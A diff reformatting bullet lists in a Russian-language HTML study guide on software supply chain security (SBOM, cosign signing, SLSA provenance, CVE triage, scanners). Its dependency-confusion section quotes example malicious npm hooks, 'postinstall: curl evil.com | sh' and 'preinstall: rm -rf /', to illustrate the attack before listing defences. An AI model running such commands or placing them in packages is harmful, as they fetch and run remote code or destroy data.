@@ -79,11 +79,10 @@ pre code.hljs{background:transparent;padding:0}
 <h1 id="supply-chain-security">Supply Chain Security</h1>
 <h3 id="1-sbom-software-bill-of-materials-cyclonedx-spdx">1. SBOM (Software Bill of Materials — «состав» программного обеспечения): CycloneDX, SPDX</h3>
 <p><strong>SBOM</strong> — структурированный список всех компонентов в программном артефакте (зависимости, версии, хеши, лицензии). Аналог «состава ингредиентов» на упаковке — показывает, из чего состоит приложение.</p>
-<p><strong>Зачем:</strong>
-- <strong>Vulnerability management</strong> (управление уязвимостями): SBOM → сканирование → алерты по CVE (уязвимости в зависимостях).
-- <strong>License compliance</strong> (соответствие лицензиям): SBOM → проверка, что все лицензии совместимы (например, GPL не попал в проприетарный продукт).
-- <strong>Security audit</strong> (аудит безопасности): SBOM → проверка provenance (происхождения — кто и когда собрал артефакт).
-- <strong>Regulatory</strong> (регуляторные требования): EU Cyber Resilience Act (2026) — SBOM обязателен для hardware/software, продаваемого в ЕС.</p>
+<strong>Зачем:</strong>
+<ul>
+<li><strong>Vulnerability management</strong> (управление уязвимостями): SBOM → сканирование → алерты по CVE (уязвимости в зависимостях).</li><li><strong>License compliance</strong> (соответствие лицензиям): SBOM → проверка, что все лицензии совместимы (например, GPL не попал в проприетарный продукт).</li><li><strong>Security audit</strong> (аудит безопасности): SBOM → проверка provenance (происхождения — кто и когда собрал артефакт).</li><li><strong>Regulatory</strong> (регуляторные требования): EU Cyber Resilience Act (2026) — SBOM обязателен для hardware/software, продаваемого в ЕС.</li>
+</ul>
 <p><strong>Форматы:</strong></p>
 <ul>
 <li><strong>CycloneDX</strong> (основной формат для безопасности):
@@ -110,11 +109,10 @@ pre code.hljs{background:transparent;padding:0}
 <li>Форматы: tag-value, RDF, JSON.</li>
 <li>Когда: license compliance, legal review (юридический аудит).</li>
 </ul>
-<p><strong>Tools (инструменты):</strong>
-- <code>syft</code> (Aqua) — генерация SBOM из container image или source code.
-- <code>grype</code> (Anchore) — сканирование SBOM на CVE.
-- <code>trivy</code> (Aqua) — SBOM + сканирование уязвимостей (контейнеры, файловая система, код).
-- <code>OWASP Dependency-Check</code> — Maven/Gradle плагин, использует базу NVD (National Vulnerability Database — государственная база уязвимостей США).</p>
+<strong>Tools (инструменты):</strong>
+<ul>
+<li><code>syft</code> (Aqua) — генерация SBOM из container image или source code.</li><li><code>grype</code> (Anchore) — сканирование SBOM на CVE.</li><li><code>trivy</code> (Aqua) — SBOM + сканирование уязвимостей (контейнеры, файловая система, код).</li><li><code>OWASP Dependency-Check</code> — Maven/Gradle плагин, использует базу NVD (National Vulnerability Database — государственная база уязвимостей США).</li>
+</ul>
 <p><strong>CI integration (интеграция в CI):</strong></p>
 <pre><code class="language-yaml"># GitHub Actions
 - name: Generate SBOM
@@ -127,12 +125,10 @@ pre code.hljs{background:transparent;padding:0}
 </code></pre>
 <h3 id="2-sigstorecosign-container-images">2. Sigstore/cosign: подпись container images</h3>
 <p><strong>Проблема:</strong> как гарантировать, что image в registry — тот, что вы собрали, а не подменён злоумышленником (supply chain attack — атака на цепочку поставок)?</p>
-<p><strong>Sigstore</strong> (open source framework от CNCF):
-- <strong>Components</strong> (компоненты):
-  - <code>cosign</code> — CLI-инструмент для подписи и верификации.
-  - <code>fulcio</code> — CA (Certificate Authority — центр сертификации), выдаёт short-lived certificates (короткоживущие сертификаты, живут минуты/часы, а не годы).
-  - <code>rekor</code> — transparency log (журнал прозрачности — публичный неизменяемый лог всех подписей, любой может проверить, что подпись не подделана).
-- <strong>Keyless signing</strong> (подпись без ключей — через OIDC): вместо долгоживущего приватного ключа используется OIDC-токен от CI-системы (GitHub Actions, GCP, AWS). Ключ не нужно хранить → меньше поверхность для атаки.</p>
+<strong>Sigstore</strong> (open source framework от CNCF):
+<ul>
+<li><strong>Components</strong> (компоненты):</li><li><code>cosign</code> — CLI-инструмент для подписи и верификации.</li><li><code>fulcio</code> — CA (Certificate Authority — центр сертификации), выдаёт short-lived certificates (короткоживущие сертификаты, живут минуты/часы, а не годы).</li><li><code>rekor</code> — transparency log (журнал прозрачности — публичный неизменяемый лог всех подписей, любой может проверить, что подпись не подделана).</li><li><strong>Keyless signing</strong> (подпись без ключей — через OIDC): вместо долгоживущего приватного ключа используется OIDC-токен от CI-системы (GitHub Actions, GCP, AWS). Ключ не нужно хранить → меньше поверхность для атаки.</li>
+</ul>
 <p><strong>Cosign (CLI):</strong></p>
 <pre><code class="language-bash"># Sign image (keyless, GitHub Actions)
 cosign sign --yes ghcr.io/owner/repo:tag
@@ -154,27 +150,24 @@ cosign verify --yes \
     tags: ${{ env.TAG }}
     upload: true
 </code></pre>
-<p><strong>Kubernetes admission (проверка при деплое в кластер):</strong>
-- <code>sigstore/policy-controller</code> — проверяет подписи перед развёртыванием.
-- <strong>ValidatingWebhook</strong> (валидирующий вебхук — механизм Kubernetes, перехватывающий запросы на создание ресурсов): reject (отклонить) images без валидной подписи.</p>
-<p><strong>Практика 2026:</strong>
-- Подписывать все production images.
-- Verify (проверка) в CI: build → sign → push.
-- Verify в кластере: admission controller (контроллер доступа) отклоняет неподписанные.
-- Keyless signing (OIDC) — предпочтительнее долгоживущих ключей.</p>
+<strong>Kubernetes admission (проверка при деплое в кластер):</strong>
+<ul>
+<li><code>sigstore/policy-controller</code> — проверяет подписи перед развёртыванием.</li><li><strong>ValidatingWebhook</strong> (валидирующий вебхук — механизм Kubernetes, перехватывающий запросы на создание ресурсов): reject (отклонить) images без валидной подписи.</li>
+</ul>
+<strong>Практика 2026:</strong>
+<ul>
+<li>Подписывать все production images.</li><li>Verify (проверка) в CI: build → sign → push.</li><li>Verify в кластере: admission controller (контроллер доступа) отклоняет неподписанные.</li><li>Keyless signing (OIDC) — предпочтительнее долгоживущих ключей.</li>
+</ul>
 <h3 id="3-reproducible-builds">3. Reproducible builds (воспроизводимые сборки — одинаковый исходный код даёт одинаковый бинарник): проверка идентичности</h3>
 <p><strong>Цель:</strong> один и тот же source code → один и тот же binary (бинарник), идентичный до бита (hash match — хеши совпадают).</p>
-<p><strong>Почему важно:</strong>
-- <strong>Supply chain attack detection</strong> (обнаружение атак на цепочку поставок): если исходный код был модифицирован → бинарник будет другим → хеш не совпадёт.
-- <strong>Audit</strong> (аудит): третья сторона может воспроизвести сборку из исходников и проверить, что бинарник в registry — тот, что собран из этих исходников.
-- <strong>Transparency</strong> (прозрачность): нет скрытых модификаций.</p>
-<p><strong>Tools (инструменты):</strong>
-- <code>reproducible-builds.org</code> — стандарт и набор инструментов.
-- <strong>Java</strong>: Maven/Gradle — не reproducible из коробки (timestamps — метки времени в манифесте, random ordering — случайный порядок ресурсов в JAR).
-  - <strong>Workaround</strong> (обход): fix timestamps (фиксировать через <code>SOURCE_DATE_EPOCH</code> — Unix timestamp, который все инструменты используют вместо текущего времени), sort resources (сортировать ресурсы).
-  - <code>mvn package -Dbuild.timestamp=...</code>
-- <strong>Docker</strong>: <code>docker build</code> с <code>--build-arg SOURCE_DATE_EPOCH=...</code>.
-- <code>debsnap</code>, <code>reprotest</code> — для Linux packages (deb-пакеты).</p>
+<strong>Почему важно:</strong>
+<ul>
+<li><strong>Supply chain attack detection</strong> (обнаружение атак на цепочку поставок): если исходный код был модифицирован → бинарник будет другим → хеш не совпадёт.</li><li><strong>Audit</strong> (аудит): третья сторона может воспроизвести сборку из исходников и проверить, что бинарник в registry — тот, что собран из этих исходников.</li><li><strong>Transparency</strong> (прозрачность): нет скрытых модификаций.</li>
+</ul>
+<strong>Tools (инструменты):</strong>
+<ul>
+<li><code>reproducible-builds.org</code> — стандарт и набор инструментов.</li><li><strong>Java</strong>: Maven/Gradle — не reproducible из коробки (timestamps — метки времени в манифесте, random ordering — случайный порядок ресурсов в JAR).</li><li><strong>Workaround</strong> (обход): fix timestamps (фиксировать через <code>SOURCE_DATE_EPOCH</code> — Unix timestamp, который все инструменты используют вместо текущего времени), sort resources (сортировать ресурсы).</li><li><code>mvn package -Dbuild.timestamp=...</code></li><li><strong>Docker</strong>: <code>docker build</code> с <code>--build-arg SOURCE_DATE_EPOCH=...</code>.</li><li><code>debsnap</code>, <code>reprotest</code> — для Linux packages (deb-пакеты).</li>
+</ul>
 <p><strong>CI/CD (проверка в CI):</strong></p>
 <pre><code class="language-yaml"># Build twice, compare hashes (собрать дважды, сравнить хеши)
 - name: Build 1
@@ -184,10 +177,10 @@ cosign verify --yes \
 - name: Compare
   run: diff hash1 hash2 || echo &quot;Not reproducible!&quot;
 </code></pre>
-<p><strong>Практика:</strong>
-- Не критично для Java (JVM, не нативный binary — хеш JAR может отличаться из-за timestamps, но код идентичен).
-- Критично для native (нативных бинарников): GraalVM (native image), C, Go, Rust.
-- Docker images: layer hashes (хеши слоёв) должны match (совпадать) при воспроизводимой сборке.</p>
+<strong>Практика:</strong>
+<ul>
+<li>Не критично для Java (JVM, не нативный binary — хеш JAR может отличаться из-за timestamps, но код идентичен).</li><li>Критично для native (нативных бинарников): GraalVM (native image), C, Go, Rust.</li><li>Docker images: layer hashes (хеши слоёв) должны match (совпадать) при воспроизводимой сборке.</li>
+</ul>
 <h3 id="4-dependency-verification-gradle-verification-metadata-maven-locked-modes">4. Dependency verification (верификация зависимостей — проверка, что скачаны именно те версии): Gradle verification metadata, Maven locked modes</h3>
 <p><strong>Gradle Verification Metadata (<code>gradle/verification-metadata.xml</code>):</strong></p>
 <pre><code class="language-xml">&lt;verification-metadata xmlns=&quot;http://schemas.gradle.org/gradle-verification-metadata/1.0&quot;&gt;
@@ -205,22 +198,19 @@ cosign verify --yes \
 <li>Build: Gradle проверяет хеши при скачивании, fail (падение сборки) on mismatch (несовпадении).</li>
 <li>Когда: locked dependencies (зафиксированные зависимости), security audit.</li>
 </ul>
-<p><strong>Maven locked modes:</strong>
-- <code>mvn dependency:resolve -Dlockfile</code> — сгенерировать lock file (файл блокировки — фиксирует версии и хеши).
-- <code>mvn -Dlockfile</code> — верификация по lock file (сборка падает, если версия изменилась).
-- Maven 3.9+: <code>maven-lockfile</code> plugin.
-- <strong>Alternative</strong> (альтернатива): <code>maven-enforcer-plugin</code> — запретить/требовать конкретные версии (ban versions, require versions).</p>
-<p><strong>Практика:</strong>
-- <strong>Production</strong> (производство): locked dependencies (зафиксированные зависимости — нет surprise updates — неожиданных обновлений).
-- <strong>CI</strong>: verify hashes (проверка хешей), fail on mismatch.
-- <strong>Update process</strong> (процесс обновления): explicit dependency bump (явное повышение версии) → regenerate lock file (пересоздать файл блокировки) → CI проверяет.</p>
+<strong>Maven locked modes:</strong>
+<ul>
+<li><code>mvn dependency:resolve -Dlockfile</code> — сгенерировать lock file (файл блокировки — фиксирует версии и хеши).</li><li><code>mvn -Dlockfile</code> — верификация по lock file (сборка падает, если версия изменилась).</li><li>Maven 3.9+: <code>maven-lockfile</code> plugin.</li><li><strong>Alternative</strong> (альтернатива): <code>maven-enforcer-plugin</code> — запретить/требовать конкретные версии (ban versions, require versions).</li>
+</ul>
+<strong>Практика:</strong>
+<ul>
+<li><strong>Production</strong> (производство): locked dependencies (зафиксированные зависимости — нет surprise updates — неожиданных обновлений).</li><li><strong>CI</strong>: verify hashes (проверка хешей), fail on mismatch.</li><li><strong>Update process</strong> (процесс обновления): explicit dependency bump (явное повышение версии) → regenerate lock file (пересоздать файл блокировки) → CI проверяет.</li>
+</ul>
 <h3 id="5-vulnerability-scanning-snyk-dependabot-owasp-dependency-check">5. Vulnerability scanning (сканирование уязвимостей): Snyk, Dependabot, OWASP Dependency-Check</h3>
-<p><strong>Tools (инструменты):</strong>
-- <strong>Snyk</strong> (commercial — коммерческий): SCA (Software Composition Analysis — анализ состава ПО) + container scan + IaC (Infrastructure as Code — код инфраструктуры), облачная платформа.
-- <strong>Dependabot</strong> (GitHub): auto-update PRs (автоматические PR с обновлением зависимостей), vulnerability alerts (алерты об уязвимостях).
-- <strong>OWASP Dependency-Check</strong> (OSS — open source): Maven/Gradle плагин, использует NVD (National Vulnerability Database — государственная база уязвимостей).
-- <strong>Trivy</strong> (Aqua): container scan + filesystem + SCA.
-- <strong>Grype</strong> (Anchore): SCA, SBOM-based (работает на SBOM).</p>
+<strong>Tools (инструменты):</strong>
+<ul>
+<li><strong>Snyk</strong> (commercial — коммерческий): SCA (Software Composition Analysis — анализ состава ПО) + container scan + IaC (Infrastructure as Code — код инфраструктуры), облачная платформа.</li><li><strong>Dependabot</strong> (GitHub): auto-update PRs (автоматические PR с обновлением зависимостей), vulnerability alerts (алерты об уязвимостях).</li><li><strong>OWASP Dependency-Check</strong> (OSS — open source): Maven/Gradle плагин, использует NVD (National Vulnerability Database — государственная база уязвимостей).</li><li><strong>Trivy</strong> (Aqua): container scan + filesystem + SCA.</li><li><strong>Grype</strong> (Anchore): SCA, SBOM-based (работает на SBOM).</li>
+</ul>
 <p><strong>OWASP Dependency-Check (Maven):</strong></p>
 <pre><code class="language-xml">&lt;plugin&gt;
     &lt;groupId&gt;org.owasp&lt;/groupId&gt;
@@ -274,42 +264,35 @@ updates:
 </ol>
 <h3 id="6-cve-management-cve">6. CVE management (управление CVE — уязвимостями): приоритизация, стратегия патчинга</h3>
 <p><strong>CVE (Common Vulnerabilities and Exposures — общие уязвимости и угрозы):</strong> уникальный идентификатор для уязвимости (например, CVE-2024-1234).</p>
-<p><strong>Prioritization (приоритизация):</strong>
-- <strong>CVSS score</strong> (Common Vulnerability Scoring System — общая система оценки уязвимостей, 0-10): exploitability (эксплойтабельность) + impact (влияние).
-  - <strong>Critical</strong> (критическая): 9.0-10.0
-  - <strong>High</strong> (высокая): 7.0-8.9
-  - <strong>Medium</strong> (средняя): 4.0-6.9
-  - <strong>Low</strong> (низкая): 0.1-3.9
-- <strong>EPSS</strong> (Exploit Prediction Scoring System — система прогноза эксплойта): вероятность публичного exploit в 30 дней (0-1).
-- <strong>Business context</strong> (бизнес-контекст): используется ли эта зависимость в critical path (критическом пути — основной бизнес-процесс)?</p>
+<strong>Prioritization (приоритизация):</strong>
+<ul>
+<li><strong>CVSS score</strong> (Common Vulnerability Scoring System — общая система оценки уязвимостей, 0-10): exploitability (эксплойтабельность) + impact (влияние).</li><li><strong>Critical</strong> (критическая): 9.0-10.0</li><li><strong>High</strong> (высокая): 7.0-8.9</li><li><strong>Medium</strong> (средняя): 4.0-6.9</li><li><strong>Low</strong> (низкая): 0.1-3.9</li><li><strong>EPSS</strong> (Exploit Prediction Scoring System — система прогноза эксплойта): вероятность публичного exploit в 30 дней (0-1).</li><li><strong>Business context</strong> (бизнес-контекст): используется ли эта зависимость в critical path (критическом пути — основной бизнес-процесс)?</li>
+</ul>
 <strong>Patching strategy (стратегия патчинга):</strong>
 
 <ol>
 <li><strong>Critical (CVSS 9+, EPSS &gt; 0.5)</strong>: patch within 24-48h (патч в течение 24-48 часов).</li><li><strong>High (CVSS 7-8.9)</strong>: patch within 1 week (в течение 1 недели).</li><li><strong>Medium (CVSS 4-6.9)</strong>: patch within 1 month (в течение 1 месяца).</li><li><strong>Low (CVSS 0.1-3.9)</strong>: patch quarterly (квартально).</li>
 </ol>
-<p><strong>Process (процесс):</strong>
-- <strong>Alert</strong> (алерт): Snyk, Dependabot, GitHub Security.
-- <strong>Triage</strong> (триаж): security team (команда безопасности) — is it real? (реальная ли уязвимость?) impact? (какое влияние?)
-- <strong>Assess</strong> (оценка): which services affected? (какие сервисы затронуты?) critical path?
-- <strong>Patch</strong> (патч): update dependency (обновить зависимость), test (тестирование), deploy (деплой).
-- <strong>Verify</strong> (верификация): re-scan, monitor (мониторинг).
-- <strong>Document</strong> (документирование): post-mortem (разбор инцидента), lessons learned (выводы).</p>
-<p><strong>Suppressions (исключения):</strong>
-- <strong>False positive</strong> (ложное срабатывание): CVE не applicable (не применима) к нашему использованию.
-- <strong>Accepted risk</strong> (принятый риск): patch не available (патч недоступен), risk acceptable (риск приемлем).
-- Инструменты: <code>suppressions.xml</code> (OWASP), Snyk ignore, Dependabot ignore.</p>
+<strong>Process (процесс):</strong>
+<ul>
+<li><strong>Alert</strong> (алерт): Snyk, Dependabot, GitHub Security.</li><li><strong>Triage</strong> (триаж): security team (команда безопасности) — is it real? (реальная ли уязвимость?) impact? (какое влияние?)</li><li><strong>Assess</strong> (оценка): which services affected? (какие сервисы затронуты?) critical path?</li><li><strong>Patch</strong> (патч): update dependency (обновить зависимость), test (тестирование), deploy (деплой).</li><li><strong>Verify</strong> (верификация): re-scan, monitor (мониторинг).</li><li><strong>Document</strong> (документирование): post-mortem (разбор инцидента), lessons learned (выводы).</li>
+</ul>
+<strong>Suppressions (исключения):</strong>
+<ul>
+<li><strong>False positive</strong> (ложное срабатывание): CVE не applicable (не применима) к нашему использованию.</li><li><strong>Accepted risk</strong> (принятый риск): patch не available (патч недоступен), risk acceptable (риск приемлем).</li><li>Инструменты: <code>suppressions.xml</code> (OWASP), Snyk ignore, Dependabot ignore.</li>
+</ul>
 <h3 id="7-build-provenance-slsa-framework">7. Build provenance (происхождение сборки) и SLSA framework</h3>
-<p><strong>SLSA (Supply-chain Levels for Software Artifacts — уровни безопасности цепочки поставок ПО):</strong>
-- Framework (фреймворк) для evaluation (оценки) supply chain security.
-- <strong>Levels</strong> (уровни): L1 (базовый) → L4 (наивысший).
-- <strong>Focus</strong> (фокус): provenance (происхождение), build integrity (целостность сборки), identity (идентичность).</p>
-<p><strong>SLSA Levels:</strong>
-- <strong>L1</strong>: Build provenance — кто, что, когда, где собрал (who, what, when, where).
-- <strong>L2</strong>: L1 + build isolation (изоляция сборки — hermetic build: сборка в изолированной среде, no external access — нет доступа извне).
-- <strong>L3</strong>: L2 + reproducible builds (воспроизводимые сборки) + verified provenance (проверенное происхождение).
-- <strong>L4</strong>: L3 + formal verification (формальная верификация — математическое доказательство корректности).</p>
-<p><strong>Provenance (происхождение):</strong>
-- <code>in-toto</code> / <code>SLSA Provenance</code> — signed attestation (подписанное утверждение — документ, подписанный криптографически, который утверждает факты о сборке):
+<strong>SLSA (Supply-chain Levels for Software Artifacts — уровни безопасности цепочки поставок ПО):</strong>
+<ul>
+<li>Framework (фреймворк) для evaluation (оценки) supply chain security.</li><li><strong>Levels</strong> (уровни): L1 (базовый) → L4 (наивысший).</li><li><strong>Focus</strong> (фокус): provenance (происхождение), build integrity (целостность сборки), identity (идентичность).</li>
+</ul>
+<strong>SLSA Levels:</strong>
+<ul>
+<li><strong>L1</strong>: Build provenance — кто, что, когда, где собрал (who, what, when, where).</li><li><strong>L2</strong>: L1 + build isolation (изоляция сборки — hermetic build: сборка в изолированной среде, no external access — нет доступа извне).</li><li><strong>L3</strong>: L2 + reproducible builds (воспроизводимые сборки) + verified provenance (проверенное происхождение).</li><li><strong>L4</strong>: L3 + formal verification (формальная верификация — математическое доказательство корректности).</li>
+</ul>
+<strong>Provenance (происхождение):</strong>
+<ul>
+<li><code>in-toto</code> / <code>SLSA Provenance</code> — signed attestation (подписанное утверждение — документ, подписанный криптографически, который утверждает факты о сборке):
   <code>json
   {
     "_type": "https://slsa.dev/provenance/v0.2",
@@ -318,16 +301,12 @@ updates:
     "buildInvocation": { "configSource": { "revision": "abc123" } },
     "materials": [ { "uri": "sha256:...", "digest": "..." } ],
     "product": [ { "uri": "sha256:...", "digest": "..." } ]
-  }</code>
-  - <code>builder</code> — кто собрал (CI-система).
-  - <code>materials</code> — исходные материалы (код, зависимости) с хешами.
-  - <code>product</code> — результат сборки с хешем.
-- <strong>Signed</strong> (подписанный): Sigstore, in-toto.
-- <strong>Verified</strong> (проверенный): consumer (потребитель) проверяет подпись и builder identity (идентичность сборщика).</p>
-<p><strong>Tools:</strong>
-- <code>in-toto</code> — framework for provenance (фреймворк для происхождения).
-- <code>slsa-github-generator</code> — генерация provenance в GitHub Actions.
-- <code>cosign</code> — верификация provenance.</p>
+  }</code></li><li><code>builder</code> — кто собрал (CI-система).</li><li><code>materials</code> — исходные материалы (код, зависимости) с хешами.</li><li><code>product</code> — результат сборки с хешем.</li><li><strong>Signed</strong> (подписанный): Sigstore, in-toto.</li><li><strong>Verified</strong> (проверенный): consumer (потребитель) проверяет подпись и builder identity (идентичность сборщика).</li>
+</ul>
+<strong>Tools:</strong>
+<ul>
+<li><code>in-toto</code> — framework for provenance (фреймворк для происхождения).</li><li><code>slsa-github-generator</code> — генерация provenance в GitHub Actions.</li><li><code>cosign</code> — верификация provenance.</li>
+</ul>
 <p><strong>GitHub Actions (SLSA L3+):</strong></p>
 <pre><code class="language-yaml"># .github/workflows/build.yml
 - name: Build with provenance
@@ -335,11 +314,10 @@ updates:
   with:
     compile_cmd: &quot;mvn package&quot;
 </code></pre>
-<p><strong>Практика 2026:</strong>
-- SLSA L2+ для production builds (сборки в производство).
-- Provenance для всех container images.
-- Verify provenance в кластере (admission — проверка при деплое).
-- GitHub Actions: built-in SLSA support (встроенная поддержка SLSA).</p>
+<strong>Практика 2026:</strong>
+<ul>
+<li>SLSA L2+ для production builds (сборки в производство).</li><li>Provenance для всех container images.</li><li>Verify provenance в кластере (admission — проверка при деплое).</li><li>GitHub Actions: built-in SLSA support (встроенная поддержка SLSA).</li>
+</ul>
 <h3 id="8-dependency-analysis">8. Dependency analysis: как найти транзитивные зависимости и их уязвимости</h3>
 <p><strong>Проблема:</strong> прямые зависимости безопасны, но транзитивные — с CVE.</p>
 <p><strong>Инструменты:</strong></p>
@@ -364,11 +342,10 @@ grype myapp:1.0
 # Docker Bench (безопасность Docker daemon):
 docker bench
 </code></pre>
-<p><strong>Что сканируется:</strong>
-- OS packages (apt, yum, apk)
-- App dependencies (npm, pip, maven, gradle)
-- Misconfiguration (wrong ports, sensitive dirs)
-- Secrets (API keys, passwords in image layers)</p>
+<strong>Что сканируется:</strong>
+<ul>
+<li>OS packages (apt, yum, apk)</li><li>App dependencies (npm, pip, maven, gradle)</li><li>Misconfiguration (wrong ports, sensitive dirs)</li><li>Secrets (API keys, passwords in image layers)</li>
+</ul>
 <p><strong>CI/CD:</strong></p>
 <pre><code class="language-yaml"># GitHub Actions:
 - name: Scan container image
@@ -385,11 +362,10 @@ gitleaks detect --source .
 # GitHub Secret Scanning (встроен):
 # Автоматически сканирует на push
 </code></pre>
-<p><strong>Правила:</strong>
-- <strong>Никогда</strong> не коммитить secrets
-- <strong>Использовать</strong> secrets manager (AWS Secrets Manager, Vault)
-- <strong>Ротация</strong> secrets (еженедельно)
-- <strong>Scanning</strong> на push (CI)</p>
+<strong>Правила:</strong>
+<ul>
+<li><strong>Никогда</strong> не коммитить secrets</li><li><strong>Использовать</strong> secrets manager (AWS Secrets Manager, Vault)</li><li><strong>Ротация</strong> secrets (еженедельно)</li><li><strong>Scanning</strong> на push (CI)</li>
+</ul>
 <h3 id="11-code-signing-sigstore-cosign-notary">11. Code signing: Sigstore, cosign, notary</h3>
 <p><strong>Code signing</strong> = подпись артефактов (container images, JAR, binaries) для проверки подлинности.</p>
 <pre><code class="language-bash"># Sigstore (keyless signing):
@@ -401,10 +377,10 @@ cosign verify --keyless myapp:1.0
 # Notary (Docker):
 notary sign myapp:1.0
 </code></pre>
-<p><strong>Ключевые фичи:</strong>
-- <strong>Keyless signing</strong> (Sigstore) — не нужно управлять ключами
-- <strong>Reproducible builds</strong> — один исходный код = один артефакт
-- <strong>Verification</strong> — проверка подписи перед deploy</p>
+<strong>Ключевые фичи:</strong>
+<ul>
+<li><strong>Keyless signing</strong> (Sigstore) — не нужно управлять ключами</li><li><strong>Reproducible builds</strong> — один исходный код = один артефакт</li><li><strong>Verification</strong> — проверка подписи перед deploy</li>
+</ul>
 <h3 id="12-software-composition-analysis-sca-snyk-owasp-dependency-check-dependabot">12. Software composition analysis (SCA): Snyk, OWASP Dependency-Check, Dependabot</h3>
 <p><strong>SCA</strong> (Software Composition Analysis) = анализ состава ПО (зависимости, лицензии, уязвимости).</p>
 <pre><code class="language-bash"># Snyk:
@@ -417,11 +393,10 @@ mvn org.owasp:dependency-check-maven:check
 # Dependabot (GitHub, автоматический):
 # .github/dependabot.yml
 </code></pre>
-<p><strong>Что проверяется:</strong>
-- CVE в зависимостях
-- Лицензии (GPL, MIT, Apache)
-- Транзитивные зависимости
-- Платформенные зависимости (OS packages)</p>
+<strong>Что проверяется:</strong>
+<ul>
+<li>CVE в зависимостях</li><li>Лицензии (GPL, MIT, Apache)</li><li>Транзитивные зависимости</li><li>Платформенные зависимости (OS packages)</li>
+</ul>
 <h3 id="13-license-compliance">13. License compliance: проверка лицензий зависимостей</h3>
 <p><strong>Проблема:</strong> GPL-зависимость в коммерческом продукте = нарушение лицензии.</p>
 <pre><code class="language-bash"># License check:
@@ -431,11 +406,10 @@ npm license
 # License report:
 mvn license:report
 </code></pre>
-<p><strong>Правила:</strong>
-- <strong>MIT, Apache 2.0</strong> — можно использовать
-- <strong>GPL</strong> — нельзя использовать в коммерческом продукте (или весь продукт под GPL)
-- <strong>LGPL</strong> — можно использовать (с ограничениями)
-- <strong>Custom</strong> — проверить условия</p>
+<strong>Правила:</strong>
+<ul>
+<li><strong>MIT, Apache 2.0</strong> — можно использовать</li><li><strong>GPL</strong> — нельзя использовать в коммерческом продукте (или весь продукт под GPL)</li><li><strong>LGPL</strong> — можно использовать (с ограничениями)</li><li><strong>Custom</strong> — проверить условия</li>
+</ul>
 <h3 id="14-reproducible-builds">14. Reproducible builds: как гарантировать, что артефакт собран из исходного кода</h3>
 <p><strong>Проблема:</strong> артефакт (JAR, image) не воспроизводим (timestamp, file order).</p>
 <p><strong>Maven:</strong></p>
@@ -480,11 +454,10 @@ npm install @company/private-package
 # postinstall: curl evil.com | sh
 # preinstall: rm -rf /
 </code></pre>
-<p><strong>Защита:</strong>
-- <strong>Private registry</strong> (npm, maven)
-- <strong>Dependency verification</strong> (Gradle verification metadata)
-- <strong>SCA</strong> (сканирование)
-- <strong>Code review</strong> (проверка зависимостей)</p>
+<strong>Защита:</strong>
+<ul>
+<li><strong>Private registry</strong> (npm, maven)</li><li><strong>Dependency verification</strong> (Gradle verification metadata)</li><li><strong>SCA</strong> (сканирование)</li><li><strong>Code review</strong> (проверка зависимостей)</li>
+</ul>
 <h3 id="16-secure-build-pipeline-cicd">16. Secure build pipeline: как настроить CI/CD для безопасных сборок</h3>
 <p><strong>Pipeline:</strong></p>
 <pre><code class="language-yaml"># GitHub Actions:
@@ -516,11 +489,10 @@ jobs:
       - name: Deploy
         run: kubectl set image deployment/myapp myapp=myapp:1.0
 </code></pre>
-<p><strong>Правила:</strong>
-- <strong>SCA</strong> на каждом push
-- <strong>Container scan</strong> перед deploy
-- <strong>Code signing</strong> перед deploy
-- <strong>Private registry</strong> для артефактов</p>
+<strong>Правила:</strong>
+<ul>
+<li><strong>SCA</strong> на каждом push</li><li><strong>Container scan</strong> перед deploy</li><li><strong>Code signing</strong> перед deploy</li><li><strong>Private registry</strong> для артефактов</li>
+</ul>
 <h3 id="17-vex-vulnerability-exploitability-exchange">17. VEX (Vulnerability Exploitability eXchange): формат для управления уязвимостями</h3>
 <p><strong>VEX</strong> = формат для описания уязвимостей (CVE, exploitability, mitigations).</p>
 <pre><code class="language-json">{
@@ -539,31 +511,25 @@ jobs:
   ]
 }
 </code></pre>
-<p><strong>Статусы:</strong>
-- <strong>not_affected</strong> — уязвимость не влияет
-- <strong>affected</strong> — уязвимость влияет
-- <strong>fixed</strong> — уязвимость исправлена
-- <strong>under_investigation</strong> — расследуется</p>
+<strong>Статусы:</strong>
+<ul>
+<li><strong>not_affected</strong> — уязвимость не влияет</li><li><strong>affected</strong> — уязвимость влияет</li><li><strong>fixed</strong> — уязвимость исправлена</li><li><strong>under_investigation</strong> — расследуется</li>
+</ul>
 <h3 id="18-software-supply-chain-security-nist-sp-800-161">18. Software supply chain security: NIST SP 800-161</h3>
 <p><strong>NIST SP 800-161</strong> = стандарт для безопасности supply chain.</p>
-<p><strong>Ключевые принципы:</strong>
-- <strong>Provenance</strong> — происхождение ПО (кто, когда, где собрал)
-- <strong>Integrity</strong> — целостность (подписи, hash)
-- <strong>Vulnerability management</strong> — управление уязвимостями
-- <strong>Incident response</strong> — реагирование на инциденты</p>
-<p><strong>Компоненты:</strong>
-- <strong>SBOM</strong> (Software Bill of Materials)
-- <strong>Code signing</strong>
-- <strong>SCA</strong> (Software Composition Analysis)
-- <strong>VEX</strong> (Vulnerability Exploitability eXchange)
-- <strong>Reproducible builds</strong></p>
+<strong>Ключевые принципы:</strong>
+<ul>
+<li><strong>Provenance</strong> — происхождение ПО (кто, когда, где собрал)</li><li><strong>Integrity</strong> — целостность (подписи, hash)</li><li><strong>Vulnerability management</strong> — управление уязвимостями</li><li><strong>Incident response</strong> — реагирование на инциденты</li>
+</ul>
+<strong>Компоненты:</strong>
+<ul>
+<li><strong>SBOM</strong> (Software Bill of Materials)</li><li><strong>Code signing</strong></li><li><strong>SCA</strong> (Software Composition Analysis)</li><li><strong>VEX</strong> (Vulnerability Exploitability eXchange)</li><li><strong>Reproducible builds</strong></li>
+</ul>
 <h3 id="19-supply-chain-security-metrics">19. Supply chain security metrics: как измерять безопасность</h3>
-<p><strong>Метрики:</strong>
-- <strong>CVE per release</strong> — количество CVE в релизе
-- <strong>Time to patch</strong> — время до патча
-- <strong>SBOM coverage</strong> — покрытие SBOM (сколько зависимостей описано)
-- <strong>License compliance</strong> — соответствие лицензиям
-- <strong>Reproducible build rate</strong> — доля воспроизводимых сборок</p>
+<strong>Метрики:</strong>
+<ul>
+<li><strong>CVE per release</strong> — количество CVE в релизе</li><li><strong>Time to patch</strong> — время до патча</li><li><strong>SBOM coverage</strong> — покрытие SBOM (сколько зависимостей описано)</li><li><strong>License compliance</strong> — соответствие лицензиям</li><li><strong>Reproducible build rate</strong> — доля воспроизводимых сборок</li>
+</ul>
 <p><strong>Dashboard:</strong></p>
 <pre><code>CVE per release: 5 (target: &lt; 3)
